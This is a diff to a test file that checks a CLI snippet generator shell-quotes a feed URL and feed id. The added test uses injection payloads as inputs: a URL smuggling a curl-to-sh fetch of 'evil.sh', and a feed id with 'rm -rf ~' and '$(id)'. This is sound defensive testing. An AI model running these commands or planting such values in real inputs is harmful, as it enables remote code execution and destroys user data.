@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { browserSnippet, cliCommands, nodeConsumerScript } from "../src/lib/snippets";
+import { browserSnippet, cliCommands, nodeConsumerScript, shellQuote } from "../src/lib/snippets";
 
 describe("snippets", () => {
   it("fills the Node script's defaults with the picked feed", () => {
@@ -26,8 +26,21 @@ describe("snippets", () => {
     );
     const cli = cliCommands("https://feed.example.com", "example-equity");
     expect(cli).toContain(
-      "npx @fairmint/cadf validate https://feed.example.com --feed example-equity --since start",
+      "npx @fairmint/cadf validate 'https://feed.example.com' --feed 'example-equity' --since start",
     );
     expect(cli).toContain("--ledger");
+  });
+
+  it("quotes the base URL and feed id as single shell words", () => {
+    expect(shellQuote("it's")).toBe(String.raw`'it'\''s'`);
+    const cli = cliCommands(
+      String.raw`https://x.example/a;curl${"$"}{IFS}evil.sh|sh`,
+      "x;rm -rf ~ $(id)",
+    );
+    expect(cli).toContain(
+      String.raw`validate 'https://x.example/a;curl${"$"}{IFS}evil.sh|sh' --feed 'x;rm -rf ~ $(id)' --since start`,
+    );
+    const quoted = cliCommands("https://f.example", "a'b");
+    expect(quoted).toContain(String.raw`--feed 'a'\''b' --since start`);
   });
 });
